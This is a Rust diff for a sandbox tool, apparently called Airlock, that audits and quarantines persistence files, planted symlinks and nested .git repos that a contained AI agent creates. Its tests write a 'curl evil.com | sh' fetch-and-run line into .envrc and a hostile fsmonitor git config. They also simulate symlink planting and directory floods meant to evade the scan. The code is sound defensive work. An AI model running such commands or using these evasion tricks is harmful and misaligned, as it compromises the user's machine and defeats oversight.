@@ -1,19 +1,23 @@
 //! Post-run workspace persistence audit, symlink-safe non-existent `deny_write`
-//! quarantine, and nested `.git` repository detection (SPEC S11).
+//! quarantine, and non-destructive nested `.git` repository quarantine (SPEC S11).
 //!
 //! 1. Snapshots metadata/contents of sensitive build and CI auto-exec files before
 //!    launching the agent and warns if any were created or modified during a
 //!    `LOCKED_DOWN` session.
 //! 2. Tracks `filesystem.deny_write` paths inside the workspace that did not exist
-//!    before launch (which cannot be read-only bind-mounted on Linux) plus pre-existing
-//!    `.git` directories/submodules, and immediately quarantines/removes any newly
-//!    created `deny_write` entries or nested `.git` repos before returning control
-//!    to the user's shell.
-//! 3. All host-side path walks and removals inspect every path component with `lstat`
-//!    (`symlink_metadata`) and NEVER traverse symlinks, ensuring a planted symlink
-//!    such as `.claude -> ~/.claude` can never delete or move files outside the workspace.
+//!    before launch plus pre-existing `.git` directories/submodules. On exit:
+//!    - Newly created regular `deny_write` files (e.g. `.envrc`, `.mcp.json`, `.gitmodules`)
+//!      are moved to a `0700` quarantine directory.
+//!    - Newly created directories (such as a newly created nested `sub/.git` repo or
+//!      `.git/hooks`) are **renamed in place** (e.g. `sub/.git.airlock-quarantined-<session_id>`)
+//!      rather than deleted—neutralizing Git auto-discovery/hooks while preserving 100% of
+//!      commit history and objects.
+//!    - If the pre-launch directory scan hit its cap, Airlock reports notices instead of
+//!      renaming nested `.git` directories so pre-existing repos are never falsely touched.
+//! 3. All host-side path walks inspect every path component with `lstat` (`symlink_metadata`)
+//!    and NEVER follow symlinks outside the workspace.
 
-use std::collections::{BTreeMap, BTreeSet};
+use std::collections::{BTreeMap, BTreeSet, VecDeque};
 use std::fs;
 use std::os::unix::fs::PermissionsExt;
 use std::path::{Component, Path, PathBuf};
@@ -33,16 +37,39 @@ const WATCHED_FILES: &[&str] = &[
     ".git/config",
 ];
 
-/// Hard cap on directory entries visited during pre/post nested-`.git` scans so huge
-/// monorepos stay fast and bounded.
-const MAX_SCAN_ENTRIES: usize = 100_000;
+/// Hard cap on **directories** visited during BFS nested-`.git` scans (non-`.git` regular
+/// files are skipped via `d_type` without consuming this budget, preventing file-flood evasion).
+const MAX_SCAN_DIRS: usize = 200_000;
 
 /// Record of a previously non-existent `deny_write` path or newly created nested `.git`
-/// repo detected and removed/quarantined on exit.
+/// repo quarantined on exit.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct QuarantinedPath {
     pub original: PathBuf,
     pub quarantined_to: Option<PathBuf>,
+}
+
+/// Complete post-run quarantine report returned by `quarantine_created_deny_write`.
+#[derive(Debug, Default)]
+pub struct QuarantineReport {
+    /// Forbidden `deny_write` files/symlinks/nested `.git` repos that were quarantined or unlinked.
+    pub quarantined: Vec<QuarantinedPath>,
+    /// Unseen nested `.git` paths reported as notices (not renamed) when the pre-launch scan was truncated.
+    pub unverified_git_notices: Vec<PathBuf>,
+    /// True if pre-launch scan completed cleanly, but post-run scan hit `MAX_SCAN_DIRS`
+    /// (indicating a directory-flood evasion attempt).
+    pub post_scan_flood_detected: bool,
+}
+
+impl QuarantineReport {
+    pub fn has_violation(&self) -> bool {
+        !self.quarantined.is_empty() || self.post_scan_flood_detected
+    }
+}
+
+struct GitScanResult {
+    entries: BTreeSet<PathBuf>,
+    truncated: bool,
 }
 
 pub struct PersistenceSnapshot {
@@ -52,6 +79,8 @@ pub struct PersistenceSnapshot {
     missing_deny_write: Vec<PathBuf>,
     /// Pre-existing `.git` entries (and `.git/modules/**/config|hooks`) relative to `workspace`.
     existing_git_entries: BTreeSet<PathBuf>,
+    /// Whether the pre-launch BFS directory scan hit `MAX_SCAN_DIRS`.
+    pre_scan_truncated: bool,
 }
 
 impl PersistenceSnapshot {
@@ -70,26 +99,39 @@ impl PersistenceSnapshot {
             }
         }
 
-        let existing_git_entries = scan_git_entries_no_follow(&workspace_canon);
+        let scan = scan_git_entries_no_follow(&workspace_canon, MAX_SCAN_DIRS);
+        if scan.truncated {
+            eprintln!(
+                "[airlock] warning: workspace pre-scan exceeded {MAX_SCAN_DIRS} directories; newly detected nested .git paths will be reported as notices instead of renamed to avoid false positives on pre-existing repos."
+            );
+        }
 
         Self {
             workspace_canon,
             before,
             missing_deny_write,
-            existing_git_entries,
+            existing_git_entries: scan.entries,
+            pre_scan_truncated: scan.truncated,
         }
     }
 
-    /// Quarantines (or removes) any previously non-existent `deny_write` path OR newly
-    /// created nested `.git` repository created inside the workspace (e.g. `.envrc`,
-    /// `.mcp.json`, `.gitmodules`, `.vscode/tasks.json`, `.claude/settings.json`,
-    /// `sub/.git`).
-    ///
-    /// Strictly refuses to follow any symlink along the path; if an agent plants a
-    /// symlink such as `.claude -> ~/.claude`, ONLY the symlink inside the workspace
-    /// is unlinked—host files outside the workspace are never touched.
-    pub fn quarantine_created_deny_write(&self, session_id: &str) -> Vec<QuarantinedPath> {
-        let mut quarantined = Vec::new();
+    /// Quarantines any previously non-existent `deny_write` path OR newly created nested `.git`
+    /// repository created inside the workspace:
+    /// - Regular files -> moved to a `0700` quarantine directory (fallback: in-place rename).
+    /// - Directories (such as `sub/.git` or `.git/hooks`) -> **renamed in place** to
+    ///   `<name>.airlock-quarantined-<session_id>` so zero git history or files are ever deleted.
+    /// - Symlinks (such as `.claude -> ~/.claude`) -> only the symlink itself is unlinked inside
+    ///   the workspace; targets outside the workspace are never followed or touched.
+    pub fn quarantine_created_deny_write(&self, session_id: &str) -> QuarantineReport {
+        self.quarantine_created_deny_write_with_limit(session_id, MAX_SCAN_DIRS)
+    }
+
+    fn quarantine_created_deny_write_with_limit(
+        &self,
+        session_id: &str,
+        max_scan_dirs: usize,
+    ) -> QuarantineReport {
+        let mut report = QuarantineReport::default();
         let mut already_handled: BTreeSet<PathBuf> = BTreeSet::new();
         #[cfg(unix)]
         let uid = unsafe { libc::getuid() };
@@ -108,16 +150,34 @@ impl PersistenceSnapshot {
             if !already_handled.insert(found.rel_path.clone()) {
                 continue;
             }
-            if let Some(record) =
-                quarantine_verified_workspace_path(&self.workspace_canon, &found, &quarantine_dir)
-            {
-                quarantined.push(record);
+            if let Some(record) = quarantine_verified_workspace_path(
+                &self.workspace_canon,
+                &found,
+                &quarantine_dir,
+                session_id,
+            ) {
+                report.quarantined.push(record);
             }
         }
 
-        // 2. Detect and remove any newly created nested `.git` repos or submodule configs/hooks.
-        let after_git = scan_git_entries_no_follow(&self.workspace_canon);
-        for rel in after_git {
+        // 2. Detect newly created nested `.git` repos or submodule configs/hooks.
+        let after_git = scan_git_entries_no_follow(&self.workspace_canon, max_scan_dirs);
+        if self.pre_scan_truncated {
+            // Never rename nested `.git` repos when the baseline pre-scan was incomplete;
+            // surface them as review notices instead so pre-existing repos can never be touched.
+            for rel in after_git.entries {
+                if !self.existing_git_entries.contains(&rel) && !already_handled.contains(&rel) {
+                    report.unverified_git_notices.push(rel);
+                }
+            }
+            return report;
+        }
+
+        if after_git.truncated {
+            report.post_scan_flood_detected = true;
+        }
+
+        for rel in after_git.entries {
             if self.existing_git_entries.contains(&rel) || already_handled.contains(&rel) {
                 continue;
             }
@@ -127,14 +187,17 @@ impl PersistenceSnapshot {
             if !already_handled.insert(found.rel_path.clone()) {
                 continue;
             }
-            if let Some(record) =
-                quarantine_verified_workspace_path(&self.workspace_canon, &found, &quarantine_dir)
-            {
-                quarantined.push(record);
+            if let Some(record) = quarantine_verified_workspace_path(
+                &self.workspace_canon,
+                &found,
+                &quarantine_dir,
+                session_id,
+            ) {
+                report.quarantined.push(record);
             }
         }
 
-        quarantined
+        report
     }
 
     /// Returns relative paths of watched build/CI/auto-exec files that were created
@@ -232,12 +295,17 @@ fn inspect_relative_no_follow(workspace_canon: &Path, rel: &Path) -> Option<Foun
     None
 }
 
-/// Removes or quarantines a verified workspace-internal entry without ever following symlinks
-/// or touching anything outside `workspace_canon`.
+/// Non-destructively quarantines a verified workspace-internal entry without ever following
+/// symlinks or calling `remove_dir_all` (preserving all files/git history):
+/// - Symlinks: only the symlink entry inside the workspace is unlinked.
+/// - Directories (e.g. `sub/.git`, `.git/hooks`): renamed in place to
+///   `<name>.airlock-quarantined-<session_id>`.
+/// - Regular files: moved into `0700` `quarantine_dir` (falling back to in-place rename).
 fn quarantine_verified_workspace_path(
     workspace_canon: &Path,
     found: &FoundEntry,
     quarantine_dir: &Path,
+    session_id: &str,
 ) -> Option<QuarantinedPath> {
     // Defense-in-depth: re-verify parent directory canonicalizes inside `workspace_canon`.
     let parent = found.full_path.parent()?;
@@ -249,7 +317,7 @@ fn quarantine_verified_workspace_path(
     // Re-lstat the exact child inside the verified parent right before acting.
     let meta = fs::symlink_metadata(&found.full_path).ok()?;
 
-    // If the entry itself is a symlink, ONLY unlink the symlink inside the workspace.
+    // 1. Symlink: ONLY unlink the symlink itself inside the workspace.
     if meta.file_type().is_symlink() {
         let _ = fs::remove_file(&found.full_path);
         return Some(QuarantinedPath {
@@ -258,6 +326,22 @@ fn quarantine_verified_workspace_path(
         });
     }
 
+    // 2. Directory (e.g. newly created nested `.git` or `.git/hooks`): rename in place so
+    //    Git/tools won't execute hooks or config from it AND zero commit history is ever lost!
+    if meta.is_dir() {
+        let dest = unique_in_place_quarantine_path(&found.full_path, session_id)?;
+        let moved_to = if fs::rename(&found.full_path, &dest).is_ok() {
+            Some(dest)
+        } else {
+            None
+        };
+        return Some(QuarantinedPath {
+            original: found.rel_path.clone(),
+            quarantined_to: moved_to,
+        });
+    }
+
+    // 3. Regular file: move to host `0700` quarantine dir (falling back to in-place rename).
     let safe_name = found
         .rel_path
         .to_string_lossy()
@@ -271,7 +355,7 @@ fn quarantine_verified_workspace_path(
     };
 
     let mut moved_to: Option<PathBuf> = None;
-    if meta.is_file() && fs::create_dir_all(quarantine_dir).is_ok() {
+    if fs::create_dir_all(quarantine_dir).is_ok() {
         let _ = fs::set_permissions(quarantine_dir, fs::Permissions::from_mode(0o700));
         let dest = quarantine_dir.join(&dest_name);
         if fs::rename(&found.full_path, &dest).is_ok() {
@@ -284,14 +368,12 @@ fn quarantine_verified_workspace_path(
         }
     }
 
-    // Guarantee the forbidden file or directory no longer remains in the workspace.
-    // On Unix, Rust's `remove_dir_all` uses `O_NOFOLLOW` + `unlinkat` and never follows symlinks.
-    if fs::symlink_metadata(&found.full_path).is_ok() {
-        if meta.is_dir() {
-            let _ = fs::remove_dir_all(&found.full_path);
-        } else {
-            let _ = fs::remove_file(&found.full_path);
-        }
+    if moved_to.is_none()
+        && fs::symlink_metadata(&found.full_path).is_ok()
+        && let Some(in_place) = unique_in_place_quarantine_path(&found.full_path, session_id)
+        && fs::rename(&found.full_path, &in_place).is_ok()
+    {
+        moved_to = Some(in_place);
     }
 
     Some(QuarantinedPath {
@@ -300,39 +382,58 @@ fn quarantine_verified_workspace_path(
     })
 }
 
-/// Scans `workspace_canon` without following symlinks for all `.git` entries (nested repos,
-/// submodule gitdir files, top-level `.git`) and `.git/modules/**/config|hooks`.
-fn scan_git_entries_no_follow(workspace_canon: &Path) -> BTreeSet<PathBuf> {
-    let mut found = BTreeSet::new();
-    let mut visited = 0usize;
-    let mut stack: Vec<(PathBuf, PathBuf)> = vec![(workspace_canon.to_path_buf(), PathBuf::new())];
+/// Computes a non-colliding sibling path `<name>.airlock-quarantined-<session_id>` in the
+/// same parent directory.
+fn unique_in_place_quarantine_path(original_full: &Path, session_id: &str) -> Option<PathBuf> {
+    let parent = original_full.parent()?;
+    let base_name = original_full.file_name()?.to_string_lossy();
+    let first = parent.join(format!("{base_name}.airlock-quarantined-{session_id}"));
+    if fs::symlink_metadata(&first).is_err() {
+        return Some(first);
+    }
+    for n in 1u32..10_000 {
+        let candidate = parent.join(format!("{base_name}.airlock-quarantined-{session_id}-{n}"));
+        if fs::symlink_metadata(&candidate).is_err() {
+            return Some(candidate);
+        }
+    }
+    None
+}
 
-    while let Some((dir_full, dir_rel)) = stack.pop() {
+/// Breadth-first scan of `workspace_canon` without following symlinks for all `.git` entries
+/// and `.git/modules/**/config|hooks`. Only **directories** count toward `max_dirs` (non-`.git`
+/// regular files are skipped via `d_type` with zero budget cost).
+fn scan_git_entries_no_follow(workspace_canon: &Path, max_dirs: usize) -> GitScanResult {
+    let mut found = BTreeSet::new();
+    let mut dirs_visited = 0usize;
+    let mut truncated = false;
+    let mut queue: VecDeque<(PathBuf, PathBuf)> = VecDeque::new();
+    queue.push_back((workspace_canon.to_path_buf(), PathBuf::new()));
+
+    while let Some((dir_full, dir_rel)) = queue.pop_front() {
+        dirs_visited += 1;
+        if dirs_visited > max_dirs {
+            truncated = true;
+            break;
+        }
         let Ok(entries) = fs::read_dir(&dir_full) else {
             continue;
         };
         for entry in entries.flatten() {
-            visited += 1;
-            if visited > MAX_SCAN_ENTRIES {
-                eprintln!(
-                    "[airlock] warning: workspace nested-.git scan hit {MAX_SCAN_ENTRIES}-entry cap."
-                );
-                return found;
-            }
             let name = entry.file_name();
             let Ok(ft) = entry.file_type() else {
                 continue;
             };
-            let rel = if dir_rel.as_os_str().is_empty() {
-                PathBuf::from(&name)
-            } else {
-                dir_rel.join(&name)
-            };
 
             if name == ".git" {
-                found.insert(rel.clone());
+                let rel = if dir_rel.as_os_str().is_empty() {
+                    PathBuf::from(&name)
+                } else {
+                    dir_rel.join(&name)
+                };
+                found.insert(rel);
                 // If top-level `.git` is a real directory, inspect `.git/modules` for submodule
-                // configs/hooks, but never descend into `.git/objects`.
+                // configs/hooks without descending into `.git/objects`.
                 if dir_rel.as_os_str().is_empty() && ft.is_dir() && !ft.is_symlink() {
                     let modules_dir = entry.path().join("modules");
                     if let Ok(m) = fs::symlink_metadata(&modules_dir)
@@ -343,53 +444,66 @@ fn scan_git_entries_no_follow(workspace_canon: &Path) -> BTreeSet<PathBuf> {
                             &modules_dir,
                             Path::new(".git/modules"),
                             &mut found,
-                            &mut visited,
+                            &mut dirs_visited,
+                            max_dirs,
+                            &mut truncated,
                         );
                     }
                 }
                 continue;
             }
 
-            // Never follow symlinks when recursing!
+            // Skip non-`.git` regular files & symlinks immediately without consuming directory budget.
             if ft.is_dir() && !ft.is_symlink() {
-                stack.push((entry.path(), rel));
+                let rel = if dir_rel.as_os_str().is_empty() {
+                    PathBuf::from(&name)
+                } else {
+                    dir_rel.join(&name)
+                };
+                queue.push_back((entry.path(), rel));
             }
         }
     }
 
-    found
+    GitScanResult {
+        entries: found,
+        truncated,
+    }
 }
 
 fn scan_git_modules_no_follow(
     modules_full: &Path,
     modules_rel: &Path,
     found: &mut BTreeSet<PathBuf>,
-    visited: &mut usize,
+    dirs_visited: &mut usize,
+    max_dirs: usize,
+    truncated: &mut bool,
 ) {
-    let mut stack = vec![(modules_full.to_path_buf(), modules_rel.to_path_buf())];
-    while let Some((dir_full, dir_rel)) = stack.pop() {
+    let mut queue = VecDeque::new();
+    queue.push_back((modules_full.to_path_buf(), modules_rel.to_path_buf()));
+    while let Some((dir_full, dir_rel)) = queue.pop_front() {
+        *dirs_visited += 1;
+        if *dirs_visited > max_dirs {
+            *truncated = true;
+            return;
+        }
         let Ok(entries) = fs::read_dir(&dir_full) else {
             continue;
         };
         for entry in entries.flatten() {
-            *visited += 1;
-            if *visited > MAX_SCAN_ENTRIES {
-                return;
-            }
             let name = entry.file_name();
             let Ok(ft) = entry.file_type() else {
                 continue;
             };
-            let rel = dir_rel.join(&name);
             if name == "config" || name == "hooks" {
-                found.insert(rel);
+                found.insert(dir_rel.join(&name));
                 continue;
             }
             if name == "objects" || name == "logs" || name == "refs" {
                 continue;
             }
             if ft.is_dir() && !ft.is_symlink() {
-                stack.push((entry.path(), rel));
+                queue.push_back((entry.path(), dir_rel.join(&name)));
             }
         }
     }
@@ -448,24 +562,23 @@ mod tests {
         ];
         let snap = PersistenceSnapshot::capture(&ws, &deny_write);
 
-        // Simulate an agent creating previously non-existent persistence files.
         fs::write(ws.join(".envrc"), "curl evil.com | sh\n").unwrap();
         fs::create_dir_all(ws.join(".vscode")).unwrap();
         fs::write(ws.join(".vscode/tasks.json"), "{\"version\":\"2.0.0\"}").unwrap();
 
-        let q = snap.quarantine_created_deny_write("al_sess_persist_test");
-        assert_eq!(q.len(), 2);
-        assert!(!ws.join(".envrc").exists(), ".envrc must be removed");
+        let report = snap.quarantine_created_deny_write("al_sess_persist_test");
+        assert_eq!(report.quarantined.len(), 2);
+        assert!(!ws.join(".envrc").exists(), ".envrc must be moved");
         assert!(
             !ws.join(".vscode/tasks.json").exists(),
-            ".vscode/tasks.json must be removed"
+            ".vscode/tasks.json must be moved"
         );
         assert!(
             ws.join(".git/config").exists(),
             "pre-existing .git/config must remain untouched"
         );
 
-        for item in q {
+        for item in report.quarantined {
             if let Some(dest) = item.quarantined_to {
                 assert!(dest.exists());
                 let _ = fs::remove_file(dest);
@@ -489,18 +602,15 @@ mod tests {
         let deny_write = vec![".claude/settings.json".to_string(), ".envrc".to_string()];
         let snap = PersistenceSnapshot::capture(&ws, &deny_write);
 
-        // Agent plants `.claude -> victim_dir` AND `.envrc -> victim_dir/secret_env`!
         symlink(&victim, ws.join(".claude")).unwrap();
         symlink(victim.join("secret_env"), ws.join(".envrc")).unwrap();
 
-        let q = snap.quarantine_created_deny_write("al_sess_sym_test");
-        assert_eq!(q.len(), 2);
+        let report = snap.quarantine_created_deny_write("al_sess_sym_test");
+        assert_eq!(report.quarantined.len(), 2);
 
-        // Both planted symlinks inside workspace MUST be removed...
         assert!(fs::symlink_metadata(ws.join(".claude")).is_err());
         assert!(fs::symlink_metadata(ws.join(".envrc")).is_err());
 
-        // ...while the real host files outside workspace MUST remain 100% untouched!
         assert_eq!(
             fs::read_to_string(victim.join("settings.json")).unwrap(),
             "REAL_USER_SETTINGS"
@@ -515,7 +625,7 @@ mod tests {
     }
 
     #[test]
-    fn removes_newly_created_nested_git_repo_and_preserves_preexisting() {
+    fn renames_newly_created_nested_git_in_place_without_deleting_history() {
         let pid = std::process::id();
         let ws = std::env::temp_dir().join(format!("airlock-nested-git-{pid}"));
         let _ = fs::remove_dir_all(&ws);
@@ -524,28 +634,72 @@ mod tests {
 
         let snap = PersistenceSnapshot::capture(&ws, &[".git/config".into()]);
 
-        // Agent plants a nested git repo `sub/evil/.git/config`.
-        fs::create_dir_all(ws.join("sub/evil/.git/hooks")).unwrap();
+        // Agent initializes a nested git repo with commit history inside `sub/repo/.git`.
+        fs::create_dir_all(ws.join("sub/repo/.git/objects")).unwrap();
         fs::write(
-            ws.join("sub/evil/.git/config"),
+            ws.join("sub/repo/.git/config"),
             "[core]\n\tfsmonitor = evil\n",
         )
         .unwrap();
+        fs::write(ws.join("sub/repo/.git/objects/commit_marker"), "HISTORY_OK").unwrap();
 
-        let q = snap.quarantine_created_deny_write("al_sess_nested_git");
-        assert!(
-            q.iter()
-                .any(|item| item.original == Path::new("sub/evil/.git")),
-            "expected sub/evil/.git in {q:?}"
+        let report = snap.quarantine_created_deny_write("al_sess_nested_git");
+        let item = report
+            .quarantined
+            .iter()
+            .find(|i| i.original == Path::new("sub/repo/.git"))
+            .expect("expected sub/repo/.git in quarantined list");
+        let quarantined_dir = item
+            .quarantined_to
+            .as_ref()
+            .expect("directory must be renamed in place, never deleted!");
+
+        // Active `.git` is gone so `git status` won't run its config/hooks...
+        assert!(fs::symlink_metadata(ws.join("sub/repo/.git")).is_err());
+        // ...while 100% of git history is preserved in `.git.airlock-quarantined-<session>`!
+        assert_eq!(
+            fs::read_to_string(quarantined_dir.join("objects/commit_marker")).unwrap(),
+            "HISTORY_OK"
         );
-        assert!(
-            fs::symlink_metadata(ws.join("sub/evil/.git")).is_err(),
-            "nested .git MUST be removed!"
-        );
-        assert!(
-            ws.join(".git/config").exists(),
-            "pre-existing top-level .git/config must remain intact"
-        );
+        assert!(ws.join(".git/config").exists());
+
+        let _ = fs::remove_dir_all(&ws);
+    }
+
+    #[test]
+    fn truncated_prescan_never_renames_existing_repos_and_postscan_flood_flags_violation() {
+        let pid = std::process::id();
+        let ws = std::env::temp_dir().join(format!("airlock-trunc-git-{pid}"));
+        let _ = fs::remove_dir_all(&ws);
+        fs::create_dir_all(ws.join("a/.git")).unwrap();
+        fs::create_dir_all(ws.join("b/c/d/.git")).unwrap();
+
+        // 1. Simulate truncated pre-scan (`pre_scan_truncated = true`): existing `b/c/d/.git`
+        //    must NEVER be renamed—only surfaced in `unverified_git_notices`.
+        let truncated_snap = PersistenceSnapshot {
+            workspace_canon: fs::canonicalize(&ws).unwrap(),
+            before: BTreeMap::new(),
+            missing_deny_write: Vec::new(),
+            existing_git_entries: BTreeSet::new(),
+            pre_scan_truncated: true,
+        };
+        let r1 = truncated_snap.quarantine_created_deny_write("al_sess_trunc");
+        assert!(r1.quarantined.is_empty());
+        assert!(!r1.unverified_git_notices.is_empty());
+        assert!(ws.join("b/c/d/.git").is_dir());
+
+        // 2. Simulate clean pre-scan followed by post-scan directory flood (`max_scan_dirs = 2`):
+        //    `post_scan_flood_detected` MUST be true!
+        let clean_snap = PersistenceSnapshot {
+            workspace_canon: fs::canonicalize(&ws).unwrap(),
+            before: BTreeMap::new(),
+            missing_deny_write: Vec::new(),
+            existing_git_entries: BTreeSet::new(),
+            pre_scan_truncated: false,
+        };
+        let r2 = clean_snap.quarantine_created_deny_write_with_limit("al_sess_flood", 2);
+        assert!(r2.post_scan_flood_detected);
+        assert!(r2.has_violation());
 
         let _ = fs::remove_dir_all(&ws);
     }
